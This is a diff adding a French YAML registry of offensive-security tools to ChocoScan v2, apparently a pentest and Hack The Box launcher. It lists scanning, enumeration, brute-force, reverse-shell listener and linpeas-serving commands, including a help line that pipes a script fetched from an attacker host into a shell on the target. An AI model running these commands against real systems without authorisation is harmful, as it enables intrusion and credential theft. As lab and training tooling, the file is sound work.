@@ -1,0 +1,209 @@
+# ─────────────────────────────────────────────────────────────────────────────
+# ChocoScan v2 — registre des outils
+#
+# Ajouter un outil = ajouter une entrée ici, aucun code à écrire.
+#
+#   id          identifiant unique
+#   name        nom affiché sur le bouton
+#   phase       recon | enum | exploits | access | post
+#   needs       binaire requis (vérifié avec `which`)
+#   cmd         commande, découpée comme un shell (shlex) PUIS remplie :
+#               chaque {variable} reste UN SEUL argument, pas d'injection possible.
+#   parser      (optionnel) nmap | ffuf | searchsploit -> alimente le workspace
+#   root        (optionnel) true si l'outil a besoin des droits root
+#   help        une ligne d'explication
+#
+# Variables disponibles :
+#   {target}  cible du workspace        {url}     une URL découverte
+#   {domain}  domaine (ex: box.htb)     {query}   texte libre (searchsploit)
+#   {user} {password}                   {lhost} {lport} {http_port}
+#   {wordlist_dirs} {wordlist_vhosts} {wordlist_users} {wordlist_passwords}
+#   {out}     chemin de sortie du job (fourni automatiquement)
+#   {peas_dir} dossier où tu ranges linpeas.sh / winPEAS.exe
+# ─────────────────────────────────────────────────────────────────────────────
+
+defaults:
+  wordlist_dirs: /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt
+  wordlist_vhosts: /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt
+  wordlist_users: /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt
+  wordlist_passwords: /usr/share/wordlists/rockyou.txt
+  lport: "4444"
+  http_port: "8000"
+  peas_dir: ~/tools/peas
+  user: ""
+  password: ""
+
+phases:
+  recon: Recon
+  enum: Énumération
+  exploits: Recherche d'exploits
+  access: Accès initial
+  post: Post-exploitation
+
+tools:
+  # ── Recon ──────────────────────────────────────────────────────────────────
+  - id: nmap-quick
+    name: Nmap rapide
+    phase: recon
+    needs: nmap
+    cmd: nmap -sC -sV -T4 -oX {out}.xml {target}
+    parser: nmap
+    help: Top 1000 ports, scripts par défaut et versions. Remplit les services du workspace.
+
+  - id: nmap-full
+    name: Nmap tous les ports
+    phase: recon
+    needs: nmap
+    cmd: nmap -p- -sV --min-rate 2000 -T4 -oX {out}.xml {target}
+    parser: nmap
+    help: Les 65535 ports TCP. Plus long, mais trouve les services cachés.
+
+  - id: nmap-udp
+    name: Nmap UDP (top 100)
+    phase: recon
+    needs: nmap
+    root: true
+    cmd: nmap -sU --top-ports 100 -sV -oX {out}.xml {target}
+    parser: nmap
+    help: SNMP, TFTP, DNS... Nécessite root.
+
+  - id: whatweb
+    name: WhatWeb
+    phase: recon
+    needs: whatweb
+    cmd: whatweb -a 3 {url}
+    help: Identifie la stack web (CMS, framework, serveur).
+
+  - id: ffuf-dirs
+    name: Ffuf répertoires
+    phase: recon
+    needs: ffuf
+    cmd: ffuf -u {url}/FUZZ -w {wordlist_dirs} -ac -of json -o {out}.json
+    parser: ffuf
+    help: Fuzzing de répertoires et fichiers, filtrage automatique (-ac).
+
+  - id: ffuf-vhosts
+    name: Ffuf vhosts
+    phase: recon
+    needs: ffuf
+    cmd: 'ffuf -u {url} -H "Host: FUZZ.{domain}" -w {wordlist_vhosts} -ac -of json -o {out}.json'
+    parser: ffuf
+    help: Cherche les virtual hosts cachés (dev., admin., api....). Très courant sur HTB.
+
+  - id: gobuster-dir
+    name: Gobuster dir
+    phase: recon
+    needs: gobuster
+    cmd: gobuster dir -u {url} -w {wordlist_dirs} -q
+    help: Alternative à ffuf pour les répertoires.
+
+  - id: feroxbuster
+    name: Feroxbuster
+    phase: recon
+    needs: feroxbuster
+    cmd: feroxbuster -u {url} -w {wordlist_dirs} -q --no-state
+    help: Fuzzing récursif de répertoires.
+
+  - id: nikto
+    name: Nikto
+    phase: recon
+    needs: nikto
+    cmd: nikto -h {url}
+    help: Scanner de vulnérabilités web classiques.
+
+  # ── Énumération ────────────────────────────────────────────────────────────
+  - id: smb-null
+    name: SMB partages (anonyme)
+    phase: enum
+    needs: smbclient
+    cmd: smbclient -N -L //{target}
+    help: Liste les partages SMB sans identifiants.
+
+  - id: nxc-smb
+    name: NetExec SMB
+    phase: enum
+    needs: nxc
+    cmd: nxc smb {target} -u {user} -p {password} --shares
+    help: Partages accessibles avec (ou sans) identifiants. Laisse user/password vides pour une session nulle.
+
+  - id: nxc-users
+    name: NetExec utilisateurs
+    phase: enum
+    needs: nxc
+    cmd: nxc smb {target} -u {user} -p {password} --users --rid-brute
+    help: Énumère les comptes (RID brute).
+
+  - id: enum4linux
+    name: enum4linux-ng
+    phase: enum
+    needs: enum4linux-ng
+    cmd: enum4linux-ng -A {target}
+    help: Énumération SMB/RPC complète.
+
+  - id: ldap-base
+    name: LDAP contextes
+    phase: enum
+    needs: ldapsearch
+    cmd: ldapsearch -x -H ldap://{target} -s base namingcontexts
+    help: Récupère le nom de domaine AD via LDAP anonyme.
+
+  - id: showmount
+    name: NFS exports
+    phase: enum
+    needs: showmount
+    cmd: showmount -e {target}
+    help: Liste les partages NFS exportés.
+
+  - id: snmpwalk
+    name: SNMP walk (public)
+    phase: enum
+    needs: snmpwalk
+    cmd: snmpwalk -v2c -c public {target}
+    help: Lit la MIB SNMP avec la communauté "public".
+
+  # ── Recherche d'exploits ───────────────────────────────────────────────────
+  - id: searchsploit
+    name: Searchsploit
+    phase: exploits
+    needs: searchsploit
+    cmd: searchsploit -j {query}
+    parser: searchsploit
+    help: Cherche dans Exploit-DB. Astuce, le bouton "tous les services" le lance pour chaque version détectée.
+
+  - id: nmap-vuln
+    name: Nmap scripts vuln
+    phase: exploits
+    needs: nmap
+    cmd: nmap -sV --script vuln -oX {out}.xml {target}
+    parser: nmap
+    help: Scripts NSE de la catégorie vuln.
+
+  # ── Accès initial ──────────────────────────────────────────────────────────
+  - id: listener
+    name: Listener netcat
+    phase: access
+    needs: nc
+    cmd: nc -lvnp {lport}
+    help: Attend un reverse shell. Tu peux taper des commandes dans la console du job.
+
+  - id: hydra-ssh
+    name: Hydra SSH
+    phase: access
+    needs: hydra
+    cmd: hydra -l {user} -P {wordlist_passwords} -t 4 ssh://{target}
+    help: Brute force SSH sur un utilisateur. Seulement sur une cible autorisée.
+
+  # ── Post-exploitation ──────────────────────────────────────────────────────
+  - id: serve-peas
+    name: Servir linpeas/winpeas
+    phase: post
+    needs: python3
+    cmd: python3 -m http.server {http_port} -d {peas_dir}
+    help: "Sur la cible : curl http://LHOST:PORT/linpeas.sh | sh > /tmp/lp.txt"
+
+  - id: chocoprivesc
+    name: Analyser avec ChocoPrivesc
+    phase: post
+    needs: chocoprivesc
+    cmd: chocoprivesc -f {peas_file} --verbose
+    help: Corrèle une sortie linpeas/winpeas avec GTFOBins et LOLBAS.
